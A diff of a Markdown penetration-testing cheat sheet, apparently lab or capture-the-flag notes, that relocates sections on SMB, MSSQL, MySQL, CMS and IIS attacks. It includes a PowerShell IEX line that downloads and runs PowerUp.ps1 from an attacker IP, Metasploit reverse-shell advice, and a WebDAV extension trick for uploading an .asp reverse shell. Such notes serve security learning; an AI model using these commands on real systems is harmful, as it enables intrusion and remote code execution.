@@ -1,97 +1,3 @@
-## SMB (ports 135, 139, 445)
-* enum4linux [target host] » Enumeration
-* nmap -vv -Pn --script smb-vuln* [target ip] » returns known vulnerabilities with system
-* Search metasploit for scripts for those vulnerabilities
-* Add payloads » use show payloads in metasploit, reverse tcp shell is most reliable
-* Connect with smbclient (need to escape \\)
-* smbclient \\\\[ip]\\folder (usually share)
-* Fingerprint SMB with smbclient -L [ip]
-
-
-## smtp (Port 25)
-* During enumeration, look for Hello: 
-|     220 Mail Service ready
-|     EHLO Invalid domain address.
-to verify it is behaving like an smtp server
-* View commands and syntax http://www.samlogic.net/articles/smtp-commands-reference.htm
-
-
-##MSSQL (port 1433)
-* nmap scripts - Enumerate and run commands. I.e. https://nmap.org/nsedoc/scripts/ms-sql-xp-cmdshell.html
-* xp_cmdshell - powerful extended procedure used to run the command line from MSSQL
-* mssqlclient.py - Python script to connect to MSSQL remotely
-
-## MySQL (port 3306)
-* Authentication Bypass - https://www.exploit-db.com/exploits/19092
-
-
-## Tools MISC
-
-*gobuster* - as go to directory enumeration
-
-*BurpSuite* - Burp Suite tricks: Watch ippsec popcorn
-
-*nmap* - to run vulnerability scan, "nmap --script vuln [ip]"
-
-*exiftool* - Read and write meta information in files
-
-*msfvenom* - 
- * To understand flags: https://github.com/rapid7/metasploit-framework/wiki/How-to-use-msfvenom 
- * also look at https://netsec.ws/?p=331 for examples
- * When using netcat, need Inline reverse shell (/shell_reverse_tcp as opposed to the stager /shell/reverse_tcp)
-
-*cadaver* - Command-line WebDAV client for linux
-
-*thunderbird* - Mozzila email client
-
-*enum4linux* - smb enumeration script
-
-*smbclient* - ftp like smb client
-
-## Infiltration/Exfiltration
-```
-wget
-Windows powershell version of wget ex:
-IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
-curl
-base64 encode file, copy contents, then paste where needed
-```
-
-## CMS Exploitation/Info 
-```sh
-nikto -h [target ip][optional: port] » Default is port 80
-```
-* Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
-
-* Drupal
-   * Default files: CHANGELOG.txt
-   * droopescan
-* Wordpress
-   Default files:
-   * wp-config.php
-   * wp-admin (DIR)
-   * wpscan
-* Microsoft IIS
-  * Hosted files stored in c:\Inetpub\wwwroot
-  * use cadaver to check for WebDav
-  * Upload .asp reverse shell. If filtering for .asp uploads, do: 
-```sh
-cadaver <target>
-dav:/> put shell.asp.txt
-dav:/> copy shell.asp.txt shell.asp;.txt # alternative to `copy` is `move`
-```
-  
-
-
-## Password Cracking
-* John the ripper
-```sh
-john -h
-ex.
-john --wordlist= pword.txt
-```
-
-
 ## Local Enumeration and Privilege Escalation
 ### Windows
 * http://www.fuzzysecurity.com/tutorials/16.html
@@ -250,6 +156,99 @@ p.waitFor()
 * Other shell resources
  * pentest monkey
  * python-pty-shells
+
+## SMB (ports 135, 139, 445)
+* enum4linux [target host] » Enumeration
+* nmap -vv -Pn --script smb-vuln* [target ip] » returns known vulnerabilities with system
+* Search metasploit for scripts for those vulnerabilities
+* Add payloads » use show payloads in metasploit, reverse tcp shell is most reliable
+* Connect with smbclient (need to escape \\)
+* smbclient \\\\[ip]\\folder (usually share)
+* Fingerprint SMB with smbclient -L [ip]
+
+
+## smtp (Port 25)
+* During enumeration, look for Hello: 
+|     220 Mail Service ready
+|     EHLO Invalid domain address.
+to verify it is behaving like an smtp server
+* View commands and syntax http://www.samlogic.net/articles/smtp-commands-reference.htm
+
+
+##MSSQL (port 1433)
+* nmap scripts - Enumerate and run commands. I.e. https://nmap.org/nsedoc/scripts/ms-sql-xp-cmdshell.html
+* xp_cmdshell - powerful extended procedure used to run the command line from MSSQL
+* mssqlclient.py - Python script to connect to MSSQL remotely
+
+## MySQL (port 3306)
+* Authentication Bypass - https://www.exploit-db.com/exploits/19092
+
+
+## Tools MISC
+
+*gobuster* - as go to directory enumeration
+
+*BurpSuite* - Burp Suite tricks: Watch ippsec popcorn
+
+*nmap* - to run vulnerability scan, "nmap --script vuln [ip]"
+
+*exiftool* - Read and write meta information in files
+
+*msfvenom* - 
+ * To understand flags: https://github.com/rapid7/metasploit-framework/wiki/How-to-use-msfvenom 
+ * also look at https://netsec.ws/?p=331 for examples
+ * When using netcat, need Inline reverse shell (/shell_reverse_tcp as opposed to the stager /shell/reverse_tcp)
+
+*cadaver* - Command-line WebDAV client for linux
+
+*thunderbird* - Mozzila email client
+
+*enum4linux* - smb enumeration script
+
+*smbclient* - ftp like smb client
+
+## Infiltration/Exfiltration
+```
+wget
+Windows powershell version of wget ex:
+IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
+curl
+base64 encode file, copy contents, then paste where needed
+```
+
+## CMS Exploitation/Info 
+```sh
+nikto -h [target ip][optional: port] » Default is port 80
+```
+* Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
+
+* Drupal
+   * Default files: CHANGELOG.txt
+   * droopescan
+* Wordpress
+   Default files:
+   * wp-config.php
+   * wp-admin (DIR)
+   * wpscan
+* Microsoft IIS
+  * Hosted files stored in c:\Inetpub\wwwroot
+  * use cadaver to check for WebDav
+  * Upload .asp reverse shell. If filtering for .asp uploads, do: 
+```sh
+cadaver <target>
+dav:/> put shell.asp.txt
+dav:/> copy shell.asp.txt shell.asp;.txt # alternative to `copy` is `move`
+```
+  
+
+
+## Password Cracking
+* John the ripper
+```sh
+john -h
+ex.
+john --wordlist= pword.txt
+```
 
 ## Metasploit search tips
 * "search help"
